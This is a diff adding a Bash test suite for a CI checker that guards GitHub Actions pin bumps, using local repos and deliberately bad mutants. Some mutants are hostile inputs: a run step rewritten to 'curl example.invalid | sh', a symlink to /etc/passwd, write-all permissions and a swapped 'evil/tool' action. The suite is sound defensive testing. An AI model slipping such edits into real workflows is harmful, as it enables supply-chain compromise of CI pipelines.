@@ -1,0 +1,69 @@
+#!/usr/bin/env bash
+# SPDX-License-Identifier: MPL-2.0
+# Hermetic tests for verify-pin-diff.sh: local git repos stand in for upstream.
+# Every mutant is one way a bad "pin bump" could look; each must be refused.
+set -uo pipefail
+HERE="$(cd "$(dirname "${BASH_SOURCE[0]}")/.." && pwd)"
+T="$(mktemp -d)"; trap 'rm -rf -- "${T:?}"' EXIT
+export GIT_AUTHOR_NAME=t GIT_AUTHOR_EMAIL=t@example.invalid GIT_COMMITTER_NAME=t GIT_COMMITTER_EMAIL=t@example.invalid
+export GIT_CONFIG_GLOBAL=/dev/null GIT_CONFIG_NOSYSTEM=1
+pass=0 failed=0
+
+# Upstream: acme/tool has v1.0.0 and an annotated v1.1.0; evil/tool has v1.1.0.
+mk_up() { git init -q -b main "$T/up/$1"; }
+tag() { git -C "$T/up/$1" commit -q --allow-empty -m "$2"; if [ "${3:-}" = a ]; then git -C "$T/up/$1" tag -a -m "$2" "$2"; else git -C "$T/up/$1" tag "$2"; fi; git -C "$T/up/$1" rev-parse HEAD; }
+mk_up acme/tool; OLD="$(tag acme/tool v1.0.0)"; NEW="$(tag acme/tool v1.1.0 a)"
+mk_up evil/tool; EVIL="$(tag evil/tool v1.1.0)"
+
+W=.github/workflows/ci.yml L=.github/workflows/actions.lock
+wf() { # wf <sha> <tag>
+  printf 'name: ci\non: push\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: acme/tool@%s # %s\n      - run: |\n          echo hello\n' "$1" "$2"
+}
+lock() { # lock <sha> <tag> [repo_id]
+  printf "version: 'v0.0.3'\nworkflows:\n    '%s':\n        - 'acme/tool@%s'\ndependencies:\n    'acme/tool@%s':\n        ref: '%s'\n        commit: 'sha1-%s'\n        owner_id: 1\n        repo_id: %s\n" "$W" "$1" "$1" "$2" "$1" "${3:-2}"
+}
+R="$T/repo"; git init -q -b main "$R"; mkdir -p "$R/.github/workflows"
+wf "$OLD" v1.0.0 > "$R/$W"; lock "$OLD" v1.0.0 > "$R/$L"
+echo readme > "$R/README"; git -C "$R" add -A; git -C "$R" commit -qm base; BASE="$(git -C "$R" rev-parse HEAD)"
+: > "$T/holds"
+
+# case <name> <expected rc> <expected text> <mutation shell code, run in $R>
+t() {
+  local name="$1" want="$2" text="$3" out rc
+  git -C "$R" checkout -q -f "$BASE"; git -C "$R" clean -qfd
+  wf "$NEW" v1.1.0 > "$R/$W"; lock "$NEW" v1.1.0 > "$R/$L"
+  (cd "$R" && eval "$4")
+  git -C "$R" add -A; git -C "$R" commit -qm "$name" --allow-empty
+  out="$(VERIFY_UPSTREAM_BASE="$T/up" BUMP_HOLDS="$T/holds" bash "$HERE/verify-pin-diff.sh" "$R" "$BASE" HEAD 2>&1)"; rc=$?
+  if [ "$rc" = "$want" ] && grep -qF -- "$text" <<<"$out"; then
+    pass=$((pass + 1)); echo "  ok   $name"
+  else
+    failed=$((failed + 1)); echo "  FAIL $name: rc=$rc want=$want out=[$out]"
+  fi
+}
+t "honest bump passes" 0 PASS ':'
+t "sha is not the tag's commit" 1 "not $EVIL" 'wf "$EVIL" v1.1.0 > $W; lock "$EVIL" v1.1.0 > $L'
+t "tag does not exist" 1 "does not exist" 'wf "$NEW" v9.9.9 > $W; lock "$NEW" v9.9.9 > $L'
+t "downgrade" 1 "goes backwards" 'wf "$OLD" v0.9.0 > $W; lock "$OLD" v0.9.0 > $L'
+t "action swapped" 1 "parsed YAML" 'sed -i s,acme/tool@,evil/tool@, $W'
+t "run step edited too" 1 "parsed YAML" 'sed -i "s/echo hello/curl example.invalid | sh/" $W'
+t "uses text inside a run block" 1 "parsed YAML" 'sed -i "s,echo hello,uses: acme/tool@$NEW # v1.1.0," $W'
+t "line added" 1 "added or removed" 'echo "      - run: id" >> $W'
+t "permission widened on a new line" 1 "added or removed" 'sed -i "s/^on: push/on: push\npermissions: write-all/" $W'
+t "branch ref instead of SHA" 1 "parsed YAML" 'sed -i "s,@$NEW,@main," $W'
+t "another file" 1 "not a workflow" 'echo x > README'
+t "new workflow" 1 "only in-place edits" 'cp $W .github/workflows/extra.yml'
+t "mode change" 1 "only in-place edits" 'chmod +x $W; git update-index --chmod=+x $W'
+t "workflow made a symlink" 1 "only in-place edits" 'ln -sf /etc/passwd $W'
+t "lock left stale" 1 "does not agree" 'lock "$OLD" v1.0.0 > $L'
+t "lock commit swapped" 1 "disagrees with its own record" 'sed -i "s/sha1-$NEW/sha1-$EVIL/" $L'
+t "lock record wholly forged" 1 "not $EVIL" 'lock "$EVIL" v1.1.0 > $L'
+t "lock repo_id moved" 1 "different owner_id or repo_id" 'lock "$NEW" v1.1.0 999 > $L'
+t "lock gains a dependency" 1 "new dependency" 'printf "    %s:\n        ref: %s\n        commit: %s\n        owner_id: 3\n        repo_id: 4\n" "'\''evil/tool@$EVIL'\''" v1.1.0 "sha1-$EVIL" >> $L'
+echo acme/tool > "$T/holds"; t "held action" 1 "is held" ':'; : > "$T/holds"
+FIRST_PARTY_OWNERS=acme t "first-party owner" 1 "first-party" ':'
+mv "$T/up" "$T/up.gone"; t "upstream unreachable is an error, not a pass" 2 "cannot read tags" ':'; mv "$T/up.gone" "$T/up"
+
+echo
+[ "$failed" = 0 ] || { echo "verify-pin-diff-test: $failed failure(s), $pass passed"; exit 1; }
+echo "verify-pin-diff-test: all $pass check(s) passed"
